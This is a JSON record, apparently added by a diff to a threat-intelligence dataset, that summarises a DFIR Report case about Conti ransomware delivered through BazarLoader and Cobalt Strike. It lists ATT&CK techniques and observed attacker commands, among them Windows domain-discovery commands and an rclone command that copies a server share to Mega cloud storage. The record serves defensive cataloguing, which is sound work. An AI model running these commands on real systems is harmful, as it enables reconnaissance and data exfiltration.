@@ -1,0 +1,85 @@
+{
+ "id": "2021-11-29-dfir-report-continuing-the-bazar-ransomware-story",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "CONTInuing the Bazar Ransomware Story",
+ "url": "https://thedfirreport.com/2021/11/29/continuing-the-bazar-ransomware-story/",
+ "published": "2021-11-29",
+ "summary": "In this report we will discuss a case from early August where we witnessed threat actors utilizing BazarLoader and Cobalt Strike to accomplish their mission of encrypting systems with Conti ransomware. The normal list of discovery tools were used during this case such as AdFind, Net, Ping, PowerView, and Nltest. Rclone was used to exfiltrate […]",
+ "techniques": [
+  "T1218.010",
+  "T1218.005",
+  "T1218.011",
+  "T1567.002",
+  "T1105",
+  "T1059.005",
+  "T1059.007",
+  "T1059.001",
+  "T1055",
+  "T1486",
+  "T1482",
+  "T1047",
+  "T1021.002",
+  "T1124",
+  "T1021.001",
+  "T1566.001",
+  "T1087.002",
+  "T1087.001",
+  "T1057",
+  "T1083",
+  "T1590.005"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "tasklist /s <REDACTED>",
+   "program": "tasklist.exe",
+   "truncated": true,
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /dom",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"administrator\"",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rclone.exe copy --max-age 2y \"\\\\SERVER\\Shares\" Mega:DATA -q --ignore-existing --auto-confirm --multi-thread-streams 7 --transfers 7 --bwlimit 10M",
+   "program": "rclone.exe",
+   "section": "Exfiltration"
+  }
+ ]
+}
